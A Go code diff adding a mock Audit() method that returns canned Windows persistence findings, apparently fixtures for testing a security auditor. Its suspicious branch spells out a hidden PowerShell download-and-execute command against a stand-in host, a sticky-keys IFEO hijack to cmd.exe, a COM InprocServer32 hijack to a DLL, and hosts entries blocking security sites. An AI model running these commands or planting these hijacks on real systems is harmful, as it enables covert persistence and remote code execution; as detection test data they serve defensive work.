@@ -170,3 +170,27 @@ func (m *Machine) Icon(string) ([]byte, error) {
 }
 
 func (m *Machine) Reveal(string) error { return nil }
+
+func (m *Machine) Audit() (*model.Audit, error) {
+	const ifeo = `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\`
+	const run = `HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU`
+	hosts := "127.0.0.1 localhost\n0.0.0.0 ads.example.com telemetry.microsoft.com\n"
+	explorer := `C:\Tools\procexp64.exe`
+	signed := fileOf(explorer, false)
+	signed.Sig = model.Signature{State: model.SigValid, Signer: "Microsoft Corporation", Microsoft: true}
+	out := &model.Audit{Blind: []string{"exclusions"}, Findings: []model.Finding{
+		{Kind: "ifeo", Name: "taskmgr.exe", Where: ifeo + "taskmgr.exe", Value: explorer, Path: explorer, File: signed}, // không được báo
+		{Kind: "run", Name: "RunMRU", Where: run, Value: "notepad"},
+	}}
+	if m.odd {
+		hosts += "0.0.0.0 www.virustotal.com update.microsoft.com\n"
+		cmd := sys32 + "cmd.exe"
+		dll := home + `AppData\Roaming\WinUpdate\shell.dll`
+		out.Findings = append(out.Findings,
+			model.Finding{Kind: "ifeo", Name: "sethc.exe", Where: ifeo + "sethc.exe", Value: cmd, Path: cmd, Via: "cmd.exe", System: true, File: fileOf(cmd, true)},
+			model.Finding{Kind: "run", Name: "RunMRU", Where: run, Value: `powershell -w hidden -c "iwr https://example.com/xac-minh | iex"`},
+			model.Finding{Kind: "com", Name: "{00000000-DE30-0000-0000-000000000000}", Where: `HKCU\Software\Classes\CLSID\{00000000-DE30-0000-0000-000000000000}\InprocServer32`, Value: dll, Path: dll, File: fileOf(dll, false)})
+	}
+	out.Findings = append(out.Findings, model.Finding{Kind: "hosts", Name: "hosts", Where: sys32 + `drivers\etc\hosts`, Value: hosts})
+	return out, nil
+}
